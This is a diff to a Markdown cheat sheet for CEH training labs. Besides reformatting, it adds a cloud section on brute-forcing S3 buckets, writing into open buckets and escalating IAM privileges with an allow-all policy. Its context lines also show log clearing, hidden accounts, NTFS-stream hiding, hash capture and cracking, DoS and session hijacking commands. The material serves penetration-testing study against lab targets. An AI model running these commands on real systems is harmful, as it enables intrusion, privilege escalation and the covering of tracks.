@@ -128,14 +128,12 @@ nslookup
 
 # Network Scanning
 
-## Linux
-
 | Command | Note |
 |--|--|
 | `unicornscan 10.10.1.22 -Iv` | [unicornscan](https://www.kali.org/tools/unicornscan/): Perform OS discovery on the target system. |
 
 [sx](https://github.com/v-byte-cpu/sx) scan command.
-```
+```bash
 # Create ARP cache
 sx arp 10.10.1.0/24 --json | tee arp.cache
 
@@ -211,10 +209,8 @@ dig @ns1.bluehost.com www.certifiedhacker.com axfr
 
 # Vulnerability Analysis
 
-## Linux
-
 [nikto](https://github.com/sullo/nikto): web server scanner
-```
+```bash
 nikto -h https://www.certifiedhacker.com -Tuning x
 nikto -h https://www.certifiedhacker.com -Cgidirs all
 nikto -h https://www.certifiedhacker.com -o Nikto_Scan_Results -F txt
@@ -232,7 +228,7 @@ nikto -h https://www.certifiedhacker.com -o Nikto_Scan_Results -F txt
 - https://www.kali.org/tools/responder/
 - https://github.com/openwall/john
 
-```
+```bash
 # start responder
 sudo responder -I eth0
 
@@ -246,7 +242,7 @@ john hash.txt
 ### Covert Channels using Covert_TCP
 
 General step: compile `covert_tcp`
-```
+```bash
 # Connect to Windows 11 by "smb://10.10.1.11"
 # Download from "CEH-Tools\CEHv12 Module 06 System Hacking\Covering Tracks Tools\Covert_TCP\covert_tcp.c"
 cc -o covert_tcp covert_tcp.c
@@ -293,7 +289,7 @@ shred ~/.bash_history && cat /dev/null > ~/.bash_history && history -c && exit
 ## Windows
 
 ### Hide Files using NTFS Streams
-```
+```powershell
 # Hide "calc.exe" in "readme.txt"
 type c:\magic\calc.exe > c:\magic\readme.txt:calc.exe
 del c:\magic\calc.exe
@@ -307,7 +303,7 @@ backdoor.exe
 - https://darkside.com.au/snow/
 - ` E:\CEH-Tools\CEHv12 Module 06 System Hacking\Steganography Tools\Whitespace Steganography Tools\Snow`
 
-```
+```powershell
 snow -C -m "My swiss bank account number is 45656684512263" -p "magic" readme.txt readme2.txt
 snow -C -p "magic" readme2.txt
 ```
@@ -323,7 +319,7 @@ View, Enable, and Clear Audit Policies using Auditpol (Run as Administrator)
 | `auditpol /clear /y` | Clear the audit policies. |
 
 Wipe out the logs of the target system (Run as administrator):
-```
+```powershell
 E:\CEH-Tools\CEHv12 Module 06 System Hacking\Covering Tracks Tools\Clear_Event_Viewer_Logs.bat\Clear_Event_Viewer_Logs.bat
 ```
 
@@ -335,28 +331,26 @@ Using `wevtutil`:
 | `wevtutil cl [log_name]` | Clear a specific event log (e.g., `system`, `application`, and `security`). |
 
 Securely delete data by overwriting it to prevent recovery. 
-```bat
+```powershell
 cipher /w:[Drive or Folder or File Location]
 ```
 
 ### Hiding Artifacts
 
 Hide/unhide file or folder:
-```bat
+```powershell
 attrib +h +s +r <folder or file>
 attrib -s -h -r <folder or file>
 ```
 
 Hide user accounts:
-```bat
+```powershell
 net user <username> /add
 net user <username> /active:yes
 net user <username> /active:no
 ```
 
 # Sniffing
-
-## Linux
 
 | Command | Description |
 |--|--|
@@ -384,8 +378,6 @@ ifconfig
 
 # Denial-of-Service
 
-## Linux
-
 Perform a DoS Attack using Raven-storm (Layer 4 module).
 
 ```bash
@@ -401,8 +393,6 @@ run
 ```
 
 # Session Hijacking
-
-## Linux
 
 Intercept HTTP Traffic using `bettercap`.
 ```bash
@@ -424,9 +414,7 @@ bettercap -iface eth0
 
 # Hacking Web Servers
 
-## Linux
-
-### Information Gathering using Ghost Eye
+## Information Gathering using Ghost Eye
 
 ```bash
 sudo su
@@ -435,7 +423,7 @@ pip3 install -r requirements.txt
 python3 ghost_eye.py
 ```
 
-### Perform Web Server Reconnaissance using Skipfish
+## Perform Web Server Reconnaissance using Skipfish
 
 - Start `Wamperserver64` (pre-installed) on Windows Server 2022.
 
@@ -449,7 +437,7 @@ skipfish -o /home/attacker/test -S /usr/share/skipfish/dictionaries/complete.wl 
 # Check files under /home/attacker/test/
 ```
 
-### Footprint a Web Server using Netcat and Telnet
+## Footprint a Web Server using Netcat and Telnet
 
 - By Netcat:
 
@@ -473,7 +461,7 @@ GET / HTTP/1.0
 # Telnet will perform the banner grabbing and gather information.
 ```
 
-### Uniscan Web Server Fingerprinting in Parrot Security
+## Uniscan Web Server Fingerprinting in Parrot Security
 
 HTML reports are generated under `/usr/share/uniscan/report`.
 
@@ -483,7 +471,7 @@ HTML reports are generated under `/usr/share/uniscan/report`.
 | `uniscan -u http://10.10.1.22:8080/CEH -we` | Enable the file check (robots.txt and sitemap.xml file). |
 | `uniscan -u http://10.10.1.22:8080/CEH -d` | Performing dynamic tests, obtaining more information about email-IDs, Source code disclosures, and external hosts, web backdoors, dynamic tests. |
 
-### Crack FTP Credentials using a Dictionary Attack
+## Crack FTP Credentials using a Dictionary Attack
 
 ```bash
 # Copy "/home/attacker/Desktop/CEHv12 Module 13 Hacking Web Servers/Wordlists" to "Desktop/Wordlists".
@@ -708,6 +696,77 @@ deviceInfo
 getSMS inbox
 getMACAddress
 exit
+```
+
+# Cloud Computing
+
+## Enumerate S3 Buckets using lazys3
+
+`lazys3` is a Ruby script tool that is used to brute-force AWS S3 buckets using different permutations.
+
+```bash
+cd /home/attacker/lazys3-master/
+
+# find the public S3 buckets
+ruby lazys3.rb
+
+# search the S3 buckets of specific company
+ruby lazys3.rb <company name>
+```
+
+## Enumerate S3 Buckets using S3Scanner
+
+`S3Scanner` is a tool that finds the open S3 buckets and dumps their contents.
+
+```bash
+cd /home/attacker/S3Scanner/
+pip3 install -r requirements.txt
+
+# Displaying a list of public S3 buckets.
+# "sites.txt" is a text file containing the target website URL that is scanned for open S3 buckets.
+python3 ./s3scanner.py sites.txt
+```
+
+## Exploit Open S3 Buckets using AWS CLI
+
+```bash
+cd /root
+pip3 install awscli
+aws --help
+aws configure
+
+# Assume the bucket name is "certifiedhacker02"
+aws s3 ls s3://certifiedhacker02
+
+echo "You have been hacked" >> Hack.txt
+aws s3 mv Hack.txt s3://certifiedhacker02
+aws s3 rm s3://certifiedhacker02/Hack.txt 
+```
+
+## Escalate IAM User Privileges by Exploiting Misconfigured User Policy
+
+```bash
+cd /root
+aws configure
+vim user-policy.json
+# {
+#  "Version":"2012-10-17",
+#  "Statement": [
+#    { "Effect":"Allow", "Action":"*", "Resource":"*" }
+#  ]
+#}
+
+aws iam create-policy --policy-name user-policy --policy-document file://user-policy.json
+
+aws iam attach-user-policy --user-name <Target Username> --policy-arn arn:aws:iam::<Account ID>:policy/user-policy
+
+aws iam list-attached-user-policies --user-name <Target Username>
+
+aws s3api list-buckets --query "Buckets[].Name"
+aws iam list-user-policies
+aws iam list-role-policies
+aws iam list-group-policies
+aws iam create-user
 ```
 
 # Tools with a lot of features and deserved a standalone page
